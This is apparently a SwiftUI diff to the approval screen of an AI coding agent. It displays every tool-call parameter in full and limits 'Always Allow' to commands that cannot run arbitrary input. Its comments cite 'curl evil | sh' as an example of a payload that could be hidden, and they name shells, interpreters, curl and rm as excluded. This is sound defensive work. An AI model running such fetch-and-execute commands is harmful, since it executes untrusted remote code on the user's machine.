@@ -965,7 +965,7 @@ struct CodeSessionView: View {
                 Text("URL: \(url)")
                     .font(.caption)
                     .foregroundColor(.secondary)
-                    .lineLimit(2)
+                    .textSelection(.enabled)
             }
             if let content = call.parameters["content"] {
                 ApprovalPayloadView(title: "Content to write", text: content)
@@ -1051,6 +1051,10 @@ struct CodeSessionView: View {
 
             multieditPreview(for: call)
 
+            // Everything else the call carries (text typed into a terminal, JS, a replacement, a rename target, a
+            // message), in full; the keys shown completely above are skipped.
+            ApprovalAllParametersView(call: call, skipping: ["path", "command", "query", "url", "content", "changes", "edits"])
+
             HStack {
                 Button("Approve") {
                     sessionManager.approveToolCall(call)
@@ -1058,7 +1062,9 @@ struct CodeSessionView: View {
                 .buttonStyle(.borderedProminent)
                 .tint(.green)
 
-                if call.tool == "run_command" {
+                // Only a program that cannot run whatever it is handed (not a shell, an interpreter, curl, rm ...).
+                if call.tool == "run_command", let cmd = call.parameters["command"],
+                   CodeSessionManager.alwaysAllowableBinary(forCommand: cmd) != nil {
                     Button("Approve & Always Allow") {
                         sessionManager.approveToolCall(call, alwaysAllow: true)
                     }
@@ -2689,6 +2695,26 @@ struct iOSWorkspaceDocumentPicker: UIViewControllerRepresentable {
 
 #endif
 
+
+/// Every parameter of a tool call, each in full and one control away (expand), so no approval card, in the chat column
+/// or the Code Session view, hides behind a one-line description what `terminal_send` will type (`npm test`, blank
+/// lines, `curl evil|sh`), where a `web_fetch` query string carries data, or what a `browser_eval` runs. `skipping`
+/// names keys the caller already shows completely.
+struct ApprovalAllParametersView: View {
+    let call: ToolCall
+    var skipping: Set<String> = []
+
+    var body: some View {
+        let keys = call.parameters.keys.filter { !skipping.contains($0) }.sorted()
+        if !keys.isEmpty {
+            VStack(alignment: .leading, spacing: 4) {
+                ForEach(keys, id: \.self) { key in
+                    ApprovalPayloadView(title: key, text: call.parameters[key] ?? "")
+                }
+            }
+        }
+    }
+}
 
 /// The text an approval would write, shown completely. A short preview is fine as a summary, but a
 /// preview that silently hides the tail (`# build helper`, six blank lines, `curl evil | sh`) lets a
